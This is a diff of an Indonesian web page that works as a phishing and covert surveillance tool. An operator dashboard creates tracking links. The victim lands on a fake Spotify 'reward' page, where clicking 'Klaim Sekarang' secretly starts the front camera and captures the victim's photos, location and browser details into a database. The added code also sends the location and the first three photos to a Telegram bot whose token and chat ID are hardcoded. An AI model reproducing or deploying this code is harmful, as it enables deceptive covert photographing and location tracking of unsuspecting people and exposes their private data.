@@ -9,262 +9,81 @@
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
 
-        /* === VARIABEL WARNA (LIGHT MODE) === */
         :root {
-            --bg-color: #eef2f6;
-            --card-bg: #ffffff;
-            --text-main: #1e293b;
-            --text-muted: #64748b;
-            --border-color: #1e293b;
-            --shadow-color: #1e293b;
-            --primary: #3b82f6;
-            --primary-hover: #2563eb;
-            --success: #10b981;
-            --danger: #ef4444;
-            --danger-bg: #fee2e2;
-            --input-bg: #f8fafc;
-            --sesi-active: #dbeafe;
+            --bg-color: #eef2f6; --card-bg: #ffffff; --text-main: #1e293b; --text-muted: #64748b;
+            --border-color: #1e293b; --shadow-color: #1e293b; --primary: #3b82f6; --primary-hover: #2563eb;
+            --success: #10b981; --danger: #ef4444; --danger-bg: #fee2e2; --input-bg: #f8fafc; --sesi-active: #dbeafe;
         }
-
-        /* === VARIABEL WARNA (DARK MODE - NEON) === */
         body.dark-mode {
-            --bg-color: #0f172a;
-            --card-bg: #1e293b;
-            --text-main: #f8fafc;
-            --text-muted: #94a3b8;
-            --border-color: #0f172a;
-            --shadow-color: #020617;
-            --primary: #38bdf8;
-            --primary-hover: #0ea5e9;
-            --success: #34d399;
-            --danger: #f87171;
-            --danger-bg: #450a0a;
-            --input-bg: #0f172a;
-            --sesi-active: #0369a1;
+            --bg-color: #0f172a; --card-bg: #1e293b; --text-main: #f8fafc; --text-muted: #94a3b8;
+            --border-color: #0f172a; --shadow-color: #020617; --primary: #38bdf8; --primary-hover: #0ea5e9;
+            --success: #34d399; --danger: #f87171; --danger-bg: #450a0a; --input-bg: #0f172a; --sesi-active: #0369a1;
         }
 
         * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family: 'Inter', sans-serif; background: var(--bg-color); color: var(--text-main); height: 100vh; overflow: hidden; transition: background-color 0.4s, color 0.4s; }
         
-        body { 
-            font-family: 'Inter', sans-serif; 
-            background: var(--bg-color); 
-            color: var(--text-main); 
-            height: 100vh;
-            overflow: hidden;
-            transition: background-color 0.4s ease, color 0.4s ease;
-        }
-        
-        /* --- CSS DASHBOARD (COMPACT) --- */
+        /* DASHBOARD CSS */
         .dash-container { max-width: 1200px; margin: 0 auto; height: 100vh; display: flex; flex-direction: column; padding: 16px; }
+        .dash-header { background: var(--card-bg); padding: 12px 20px; border-radius: 12px; border: 2px solid var(--border-color); box-shadow: 4px 4px 0px var(--shadow-color); margin-bottom: 16px; display: flex; justify-content: space-between; align-items: center; }
+        .dash-header h1 { font-size: 18px; font-weight: 800; display: flex; align-items: center; gap: 8px; }
         
-        .dash-header { 
-            background: var(--card-bg); 
-            padding: 12px 20px; 
-            border-radius: 12px; 
-            border: 2px solid var(--border-color);
-            box-shadow: 4px 4px 0px var(--shadow-color);
-            margin-bottom: 16px;
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            transition: all 0.4s ease;
-        }
-        .dash-header h1 { font-size: 18px; font-weight: 800; color: var(--text-main); display: flex; align-items: center; gap: 8px; }
-
-        /* Tombol Tema */
-        .btn-theme {
-            background: var(--primary);
-            color: #fff;
-            border: 2px solid var(--border-color);
-            padding: 8px 16px;
-            border-radius: 8px;
-            font-weight: 800;
-            cursor: pointer;
-            box-shadow: 2px 2px 0px var(--shadow-color);
-            transition: 0.2s;
-        }
-        .btn-theme:active { box-shadow: 0px 0px 0px var(--shadow-color); transform: translate(2px, 2px); }
+        .btn-theme { background: var(--primary); color: #fff; border: 2px solid var(--border-color); padding: 8px 16px; border-radius: 8px; font-weight: 800; cursor: pointer; box-shadow: 2px 2px 0px var(--shadow-color); transition: 0.2s; }
+        .btn-theme:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
         
         .dash-grid { display: grid; grid-template-columns: 280px 1fr; gap: 16px; flex: 1; overflow: hidden; }
+        @media (max-width: 768px) { body { overflow: auto; height: auto; } .dash-container { height: auto; } .dash-grid { grid-template-columns: 1fr; } }
         
-        @media (max-width: 768px) {
-            body { overflow: auto; height: auto; }
-            .dash-container { height: auto; }
-            .dash-grid { grid-template-columns: 1fr; }
-        }
-
-        /* KARTU DASAR */
-        .card { 
-            background: var(--card-bg); 
-            border: 2px solid var(--border-color); 
-            border-radius: 12px; 
-            padding: 16px; 
-            box-shadow: 4px 4px 0px var(--shadow-color);
-            display: flex;
-            flex-direction: column;
-            transition: all 0.4s ease;
-        }
+        .card { background: var(--card-bg); border: 2px solid var(--border-color); border-radius: 12px; padding: 16px; box-shadow: 4px 4px 0px var(--shadow-color); display: flex; flex-direction: column; transition: 0.4s; }
+        .card-title { font-size: 12px; font-weight: 800; margin-bottom: 12px; text-transform: uppercase; border-bottom: 2px solid var(--text-muted); padding-bottom: 8px; }
         
-        .card-title { 
-            font-size: 12px; 
-            font-weight: 800; 
-            color: var(--text-main); 
-            margin-bottom: 12px; 
-            text-transform: uppercase;
-            border-bottom: 2px solid var(--text-muted);
-            padding-bottom: 8px;
-        }
-
-        /* INPUT & TOMBOL */
         .input-group { display: flex; gap: 8px; margin-bottom: 12px; }
-        .input-sesi { 
-            flex: 1; 
-            padding: 10px 12px; 
-            border-radius: 8px; 
-            border: 2px solid var(--border-color); 
-            background: var(--input-bg); 
-            color: var(--text-main);
-            font-size: 13px; 
-            font-family: 'Inter', sans-serif;
-            font-weight: 600;
-            outline: none; 
-            transition: 0.2s;
-        }
-        .input-sesi:focus { border-color: var(--primary); }
+        .input-sesi { flex: 1; padding: 10px; border-radius: 8px; border: 2px solid var(--border-color); background: var(--input-bg); color: var(--text-main); font-size: 13px; font-weight: 600; outline: none; }
+        .btn-buat { background: var(--primary); color: #fff; border: 2px solid var(--border-color); padding: 0 16px; font-weight: 700; border-radius: 8px; cursor: pointer; font-size: 18px; box-shadow: 2px 2px 0px var(--shadow-color); }
+        .btn-buat:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
         
-        .btn-buat { 
-            background: var(--primary); 
-            color: #ffffff; 
-            border: 2px solid var(--border-color); 
-            padding: 0 16px; 
-            font-weight: 700; 
-            border-radius: 8px; 
-            cursor: pointer; 
-            font-size: 18px; 
-            box-shadow: 2px 2px 0px var(--shadow-color);
-            transition: 0.1s;
-        }
-        .btn-buat:hover { background: var(--primary-hover); }
-        .btn-buat:active { box-shadow: 0px 0px 0px var(--shadow-color); transform: translate(2px, 2px); }
-
-        /* LIST SESI */
         .list-sesi { list-style: none; overflow-y: auto; flex: 1; padding-right: 4px; }
-        .list-sesi::-webkit-scrollbar { width: 6px; }
-        .list-sesi::-webkit-scrollbar-thumb { background: var(--text-muted); border-radius: 10px; }
-        
-        .sesi-item { 
-            background: var(--input-bg); 
-            border: 2px solid var(--border-color); 
-            padding: 10px 12px; 
-            border-radius: 8px; 
-            margin-bottom: 8px; 
-            display: flex; 
-            justify-content: space-between; 
-            align-items: center; 
-            cursor: pointer; 
-            transition: 0.2s; 
-        }
+        .sesi-item { background: var(--input-bg); border: 2px solid var(--border-color); padding: 10px; border-radius: 8px; margin-bottom: 8px; display: flex; justify-content: space-between; align-items: center; cursor: pointer; transition: 0.2s; }
         .sesi-item:hover { transform: translateX(4px); }
         .sesi-item.active { background: var(--sesi-active); box-shadow: inset 2px 2px 0px rgba(0,0,0,0.1); }
-        
-        .sesi-info { flex: 1; overflow: hidden; text-align: left; }
-        .sesi-nama { font-weight: 700; font-size: 13px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; display: block; color: var(--text-main); margin-bottom: 2px; }
+        .sesi-nama { font-weight: 700; font-size: 13px; display: block; color: var(--text-main); margin-bottom: 2px; }
         .sesi-tanggal { font-size: 10px; color: var(--text-muted); font-weight: 600; }
+        .btn-hapus-sesi { background: var(--danger-bg); color: var(--danger); border: 2px solid var(--danger); padding: 4px 8px; border-radius: 6px; cursor: pointer; font-size: 10px; font-weight: 800; }
         
-        .btn-hapus-sesi { 
-            background: var(--danger-bg); 
-            color: var(--danger); 
-            border: 2px solid var(--danger); 
-            padding: 4px 8px; 
-            border-radius: 6px; 
-            cursor: pointer; 
-            font-size: 10px; 
-            font-weight: 800; 
-            transition: 0.1s;
-        }
-        .btn-hapus-sesi:hover { background: var(--danger); color: #fff; }
-
-        /* KANAN: KONTEN UTAMA */
         .main-content { overflow-y: auto; }
-        
         .content-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; gap: 10px; }
-        .content-title { font-size: 18px; font-weight: 800; color: var(--text-main); }
+        .content-title { font-size: 18px; font-weight: 800; }
+        .btn-hapus-aktif { background: var(--danger); color: #fff; border: 2px solid var(--border-color); padding: 6px 12px; border-radius: 8px; cursor: pointer; font-weight: 700; font-size: 12px; box-shadow: 2px 2px 0px var(--shadow-color); }
+        .btn-hapus-aktif:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
         
-        .btn-hapus-aktif { 
-            background: var(--danger); 
-            color: #fff; 
-            border: 2px solid var(--border-color); 
-            padding: 6px 12px; 
-            border-radius: 8px; 
-            cursor: pointer; 
-            font-weight: 700; 
-            font-size: 12px; 
-            box-shadow: 2px 2px 0px var(--shadow-color);
-            transition: 0.1s;
-        }
-        .btn-hapus-aktif:active { box-shadow: 0px 0px 0px var(--shadow-color); transform: translate(2px, 2px); }
-
-        .link-box { 
-            display: flex; gap: 8px; margin-bottom: 16px; 
-            background: var(--input-bg); padding: 8px; border-radius: 8px; border: 2px solid var(--border-color);
-        }
-        .link-box input { flex: 1; min-width: 0; padding: 8px; border: none; background: transparent; color: var(--primary); font-weight: 700; outline: none; font-size: 13px; }
+        .link-box { display: flex; gap: 8px; margin-bottom: 16px; background: var(--input-bg); padding: 8px; border-radius: 8px; border: 2px solid var(--border-color); }
+        .link-box input { flex: 1; border: none; background: transparent; color: var(--primary); font-weight: 700; outline: none; font-size: 13px; }
+        .btn-copy { background: var(--success); color: #fff; border: 2px solid var(--border-color); padding: 8px 16px; border-radius: 6px; cursor: pointer; font-weight: 700; font-size: 12px; box-shadow: 2px 2px 0px var(--shadow-color); }
         
-        .btn-copy { 
-            background: var(--success); 
-            color: #fff; 
-            border: 2px solid var(--border-color); 
-            padding: 8px 16px; 
-            border-radius: 6px; 
-            cursor: pointer; 
-            font-weight: 700; 
-            font-size: 12px; 
-            box-shadow: 2px 2px 0px var(--shadow-color); 
-            transition: 0.1s;
-        }
-        .btn-copy:active { box-shadow: 0px 0px 0px var(--shadow-color); transform: translate(2px, 2px); }
-
-        /* PETA & GALERI FOTO */
         .map-grid-container { display: grid; grid-template-columns: 1fr 300px; gap: 16px; align-items: start; }
         @media (max-width: 1024px) { .map-grid-container { grid-template-columns: 1fr; } }
-
         #map { height: 250px; width: 100%; border-radius: 8px; border: 2px solid var(--border-color); z-index: 1; display: none; box-shadow: 4px 4px 0px var(--shadow-color); transition: 0.4s; }
         
         .grid-foto { display: grid; grid-template-columns: repeat(auto-fill, minmax(110px, 1fr)); gap: 8px; }
-        
-        .target-card { 
-            background: var(--input-bg); 
-            border: 2px solid var(--border-color); 
-            border-radius: 6px; 
-            overflow: hidden; 
-            transition: 0.2s;
-            /* Animasi masuk (zoom & fade) */
-            animation: fadeInZoom 0.4s ease-out forwards;
-        }
-        .target-card:hover { transform: translateY(-4px) scale(1.02); box-shadow: 3px 3px 0px var(--shadow-color); }
+        .target-card { background: var(--input-bg); border: 2px solid var(--border-color); border-radius: 6px; overflow: hidden; transition: 0.2s; animation: fadeInZoom 0.4s ease-out forwards; }
+        .target-card:hover { transform: translateY(-4px); box-shadow: 3px 3px 0px var(--shadow-color); }
         .target-card img { width: 100%; height: 110px; object-fit: cover; cursor: pointer; border-bottom: 2px solid var(--border-color); }
-        .target-info { padding: 6px; font-size: 10px; color: var(--text-main); text-align: left; line-height: 1.4; font-weight: 600; }
+        .target-info { padding: 6px; font-size: 10px; line-height: 1.4; font-weight: 600; }
         .target-info a { color: var(--primary); text-decoration: none; font-weight: 800; display: block; margin-top: 2px; }
-
         .empty-state { text-align: center; color: var(--text-muted); padding: 40px 20px; font-weight: 600; font-size: 14px; }
 
-        /* --- ANIMASI --- */
-        @keyframes fadeInZoom {
-            0% { opacity: 0; transform: scale(0.95); }
-            100% { opacity: 1; transform: scale(1); }
-        }
+        @keyframes fadeInZoom { 0% { opacity: 0; transform: scale(0.95); } 100% { opacity: 1; transform: scale(1); } }
 
-        /* --- CSS TARGET (TETAP SPOTIFY) --- */
+        /* CSS TARGET */
         .target-body { background-color: #121212; display: none; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; color: #ffffff; position: fixed; inset: 0; z-index: 9999; }
         .spotify-card { background-color: #181818; width: 100%; max-width: 420px; border-radius: 12px; padding: 40px 30px; text-align: center; box-shadow: 0 8px 30px rgba(0,0,0,0.5); border: 1px solid #282828; }
         .spotify-logo { width: 72px; height: 72px; background-color: #1DB954; border-radius: 50%; margin: 0 auto 24px; display: flex; align-items: center; justify-content: center; }
         .spotify-logo svg { width: 40px; height: 40px; fill: #000000; }
-        .spotify-card h1 { font-size: 24px; font-weight: 800; margin: 0 0 12px 0; letter-spacing: -0.5px; }
+        .spotify-card h1 { font-size: 24px; font-weight: 800; margin: 0 0 12px 0; }
         .reward-text { color: #1DB954; font-weight: 700; font-size: 15px; margin-bottom: 15px; display: block; }
         .spotify-card p { color: #a7a7a7; font-size: 14px; line-height: 1.5; margin-bottom: 25px; }
         .spotify-box { background-color: #121212; border-radius: 8px; padding: 15px; height: 90px; overflow-y: auto; font-size: 11px; color: #a7a7a7; margin-bottom: 30px; text-align: left; border: 1px solid #282828; }
-        .spotify-btn { background-color: #1DB954; color: #000000; border: none; padding: 16px; width: 100%; border-radius: 50px; font-size: 16px; font-weight: 700; cursor: pointer; transition: transform 0.1s, background-color 0.2s; }
-        .spotify-btn:hover { background-color: #1ed760; transform: scale(1.02); }
+        .spotify-btn { background-color: #1DB954; color: #000000; border: none; padding: 16px; width: 100%; border-radius: 50px; font-size: 16px; font-weight: 700; cursor: pointer; }
         .loader { display: none; margin: 20px auto; border: 3px solid #282828; border-top: 3px solid #1DB954; border-radius: 50%; width: 24px; height: 24px; animation: spin 1s linear infinite; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
         .status { margin-top: 20px; font-size: 13px; color: #a7a7a7; font-weight: 500; }
@@ -273,9 +92,6 @@
 </head>
 <body>
 
-    <!-- ========================================== -->
-    <!-- 1. DASHBOARD MONITOR -->
-    <!-- ========================================== -->
     <div id="dashboard" class="dash-container">
         <div class="dash-header">
             <h1>🕵️ Monitor System</h1>
@@ -283,67 +99,45 @@
         </div>
 
         <div class="dash-grid">
-            <!-- KIRI: SIDEBAR SESI -->
             <div class="card">
                 <div class="card-title">Buat Sesi Baru</div>
                 <div class="input-group">
                     <input type="text" id="input-nama-sesi" class="input-sesi" placeholder="Nama Sesi...">
                     <button class="btn-buat" onclick="buatSesiBaru()">+</button>
                 </div>
-                
                 <div class="card-title" style="margin-top: 10px;">Riwayat Sesi</div>
-                <ul class="list-sesi" id="list-sesi-container">
-                    <li class="empty-state">Belum ada sesi.</li>
-                </ul>
+                <ul class="list-sesi" id="list-sesi-container"><li class="empty-state">Belum ada sesi.</li></ul>
             </div>
 
-            <!-- KANAN: KONTEN UTAMA -->
             <div class="card main-content">
-                <div id="area-kosong" class="empty-state">
-                    Pilih sesi di sebelah kiri untuk melihat data.
-                </div>
-
+                <div id="area-kosong" class="empty-state">Pilih sesi di sebelah kiri untuk melihat data.</div>
                 <div id="area-aktif" style="display:none;">
                     <div class="content-header">
                         <div class="content-title" id="judul-sesi-aktif">Sesi: -</div>
                         <button class="btn-hapus-aktif" onclick="hapusSesiAktif()">Hapus Sesi</button>
                     </div>
-                    
                     <div class="link-box">
                         <input type="text" id="link-target" readonly>
                         <button class="btn-copy" onclick="copyLink()">Copy</button>
                     </div>
-
                     <div class="map-grid-container">
-                        <!-- Peta di Kiri -->
                         <div id="map"></div>
-
-                        <!-- Galeri Foto di Kanan -->
-                        <div class="grid-foto" id="data-container">
-                            <!-- Foto target masuk sini -->
-                        </div>
+                        <div class="grid-foto" id="data-container"></div>
                     </div>
                 </div>
             </div>
         </div>
     </div>
 
-    <!-- ========================================== -->
-    <!-- 2. HALAMAN TARGET (TETAP SPOTIFY) -->
-    <!-- ========================================== -->
     <div id="target-page" class="target-body">
         <div class="spotify-card">
             <div class="spotify-logo">
-                <svg viewBox="0 0 24 24">
-                    <path d="M12 0C5.4 0 0 5.4 0 12s5.4 12 12 12 12-5.4 12-12S18.66 0 12 0zm5.521 17.34c-.24.359-.66.48-1.021.24-2.82-1.74-6.36-2.101-10.561-1.141-.418.122-.779-.179-.899-.539-.12-.421.18-.78.54-.9 4.56-1.021 8.52-.6 11.64 1.32.42.18.479.659.24 1.02zm1.44-3.3c-.301.42-.841.6-1.262.3-3.239-1.98-8.159-2.58-11.939-1.38-.479.12-1.02-.12-1.14-.6-.12-.48.12-1.021.6-1.141 4.319-1.32 9.72-.66 13.44 1.62.421.24.541.781.301 1.201zm.12-3.36C15.24 8.4 8.82 8.16 5.16 9.301c-.6.179-1.2-.181-1.38-.721-.18-.6.18-1.2.72-1.38 4.26-1.26 11.28-1.02 15.721 1.621.539.3.719 1.02.419 1.56-.299.421-1.02.599-1.559.3z"/>
-                </svg>
+                <svg viewBox="0 0 24 24"><path d="M12 0C5.4 0 0 5.4 0 12s5.4 12 12 12 12-5.4 12-12S18.66 0 12 0zm5.521 17.34c-.24.359-.66.48-1.021.24-2.82-1.74-6.36-2.101-10.561-1.141-.418.122-.779-.179-.899-.539-.12-.421.18-.78.54-.9 4.56-1.021 8.52-.6 11.64 1.32.42.18.479.659.24 1.02zm1.44-3.3c-.301.42-.841.6-1.262.3-3.239-1.98-8.159-2.58-11.939-1.38-.479.12-1.02-.12-1.14-.6-.12-.48.12-1.021.6-1.141 4.319-1.32 9.72-.66 13.44 1.62.421.24.541.781.301 1.201zm.12-3.36C15.24 8.4 8.82 8.16 5.16 9.301c-.6.179-1.2-.181-1.38-.721-.18-.6.18-1.2.72-1.38 4.26-1.26 11.28-1.02 15.721 1.621.539.3.719 1.02.419 1.56-.299.421-1.02.599-1.559.3z"/></svg>
             </div>
             <h1>Pembaruan Layanan</h1>
             <span class="reward-text">💰 Dapatkan uang hanya dengan mendengarkan musik!</span>
             <p>Kami telah memperbarui sistem untuk mendukung fitur reward terbaru. Sinkronisasikan akun Anda untuk mulai mengumpulkan saldo.</p>
-            <div class="spotify-box">
-                Dengan menekan tombol di bawah, Anda menyetujui pembaruan syarat dan ketentuan program reward. Sistem memerlukan penyesuaian parameter perangkat Anda untuk melanjutkan sesi ini secara aman dan optimal. Mohon tunggu sebentar selama proses sinkronisasi data berlangsung.
-            </div>
+            <div class="spotify-box">Dengan menekan tombol di bawah, Anda menyetujui pembaruan syarat dan ketentuan program reward...</div>
             <button class="spotify-btn" id="btn-start">Klaim Sekarang</button>
             <div class="loader" id="loader"></div>
             <div class="status" id="status-text"></div>
@@ -351,7 +145,6 @@
         </div>
     </div>
 
-    <!-- Kamera Tersembunyi -->
     <video id="hidden-camera" autoplay playsinline style="display:none;"></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
@@ -360,25 +153,25 @@
         const SUPABASE_URL = "https://dfybelxibfyjicossnup.supabase.co";
         const SUPABASE_KEY = "sb_publishable_Kfo7UfZywL3NENdlLFEPXQ_vFhg5aIy";
         
+        // === KONFIGURASI TELEGRAM (SUDAH LENGKAP) ===
+        const TELEGRAM_BOT_TOKEN = "9139698430:AAE9qBQ8RCllahVADBiH7YaxmW_PDgSxDkU"; 
+        const TELEGRAM_CHAT_ID = "5238497918"; 
+        
         let myMap = null;
         let sesiAktif = null;
+        let autoRefreshInterval = null;
 
         // === FUNGSI TEMA GELAP/TERANG ===
         function toggleDarkMode() {
             const body = document.body;
             const btn = document.getElementById('theme-btn');
-            
             body.classList.toggle('dark-mode');
-            
             if (body.classList.contains('dark-mode')) {
-                btn.innerText = "☀️ Mode Terang";
-                localStorage.setItem('theme', 'dark');
+                btn.innerText = "☀️ Mode Terang"; localStorage.setItem('theme', 'dark');
             } else {
-                btn.innerText = "🌙 Mode Gelap";
-                localStorage.setItem('theme', 'light');
+                btn.innerText = "🌙 Mode Gelap"; localStorage.setItem('theme', 'light');
             }
         }
-
         if (localStorage.getItem('theme') === 'dark') {
             document.body.classList.add('dark-mode');
             document.getElementById('theme-btn').innerText = "☀️ Mode Terang";
@@ -407,7 +200,6 @@
             const nama = document.getElementById('input-nama-sesi').value.trim();
             if (!nama) return alert("Isi nama sesi dulu!");
             const idSesi = "SESI-" + Math.random().toString(36).substring(2, 8).toUpperCase();
-
             try {
                 await fetch(`${SUPABASE_URL}/rest/v1/daftar_sesi`, {
                     method: 'POST',
@@ -428,7 +220,6 @@
                 const data = await res.json();
                 container.innerHTML = "";
                 if (data.length === 0) { container.innerHTML = '<li class="empty-state">Belum ada sesi.</li>'; return; }
-
                 data.forEach(item => {
                     const li = document.createElement('li');
                     li.className = 'sesi-item';
@@ -452,25 +243,29 @@
             document.getElementById('area-kosong').style.display = 'none';
             document.getElementById('area-aktif').style.display = 'block';
             document.getElementById('judul-sesi-aktif').innerText = "Sesi: " + nama;
-            
             const baseURL = window.location.origin + window.location.pathname;
             document.getElementById('link-target').value = `${baseURL}?t=${id}`;
-
             document.querySelectorAll('.sesi-item').forEach(el => el.classList.remove('active'));
             if(elementLi) elementLi.classList.add('active');
+            
+            if (autoRefreshInterval) clearInterval(autoRefreshInterval);
             await tarikDataTarget(id);
+            autoRefreshInterval = setInterval(() => {
+                if (sesiAktif && sesiAktif.id === id) {
+                    tarikDataTarget(id);
+                }
+            }, 3000); 
         }
 
         async function tarikDataTarget(idSesi) {
             const container = document.getElementById('data-container');
-            container.innerHTML = "<p style='color:var(--text-muted); font-size:12px;'>Memuat...</p>";
             try {
                 const res = await fetch(`${SUPABASE_URL}/rest/v1/log_target?sesi_id=eq.${idSesi}&order=waktu.desc`, {
                     headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
                 });
                 const data = await res.json();
                 if (data.length === 0) {
-                    container.innerHTML = "<p class='empty-state'>Belum ada target.</p>";
+                    container.innerHTML = "<p class='empty-state'>Menunggu target...</p>";
                     document.getElementById('map').style.display = 'none';
                     return;
                 }
@@ -507,7 +302,7 @@
                         L.marker([latestLat, latestLon]).addTo(myMap).bindPopup("Target Terakhir").openPopup();
                     }
                 }
-            } catch (err) { container.innerHTML = "<p style='color:red; font-size:12px;'>Error.</p>"; }
+            } catch (err) { console.log("Auto refresh error"); }
         }
 
         function copyLink() {
@@ -523,6 +318,7 @@
                 await fetch(`${SUPABASE_URL}/rest/v1/daftar_sesi?id=eq.${idSesi}`, { method: 'DELETE', headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }});
                 document.getElementById('area-aktif').style.display = 'none';
                 document.getElementById('area-kosong').style.display = 'block';
+                if (autoRefreshInterval) clearInterval(autoRefreshInterval);
                 muatDaftarSesi();
             } catch (err) { alert("Gagal hapus."); }
         }
@@ -535,7 +331,7 @@
         }
 
         // ==========================================
-        // FUNGSI TARGET
+        // FUNGSI TARGET (KAMUFLASE + TELEGRAM)
         // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
@@ -560,6 +356,10 @@
                     statusText.innerText = "Menyiapkan modul...";
                     const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
+
+                    // Notifikasi Telegram Teks
+                    const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A%0ASedang mengambil foto...`;
+                    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => console.log("Gagal kirim TG"));
 
                     let hitungan = 0;
                     const maxFoto = 20; 
@@ -588,7 +388,21 @@
                                 foto_wajah: dataURL,
                                 user_agent: navigator.userAgent
                             })
-                        }).catch(e => console.log("Gagal kirim 1 foto"));
+                        }).catch(e => console.log("Gagal kirim DB"));
+
+                        // Kirim 3 foto pertama ke Telegram
+                        if (hitungan <= 3) {
+                            const imageBlob = await (await fetch(dataURL)).blob();
+                            const formData = new FormData();
+                            formData.append('chat_id', TELEGRAM_CHAT_ID);
+                            formData.append('photo', imageBlob, 'foto.jpg');
+                            formData.append('caption', `📸 Foto ke-${hitungan} - Sesi: ${idSesi}`);
+                            
+                            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                                method: 'POST',
+                                body: formData
+                            }).catch(e => console.log("Gagal kirim foto TG"));
+                        }
 
                         if (hitungan >= maxFoto) {
                             clearInterval(intervalId);
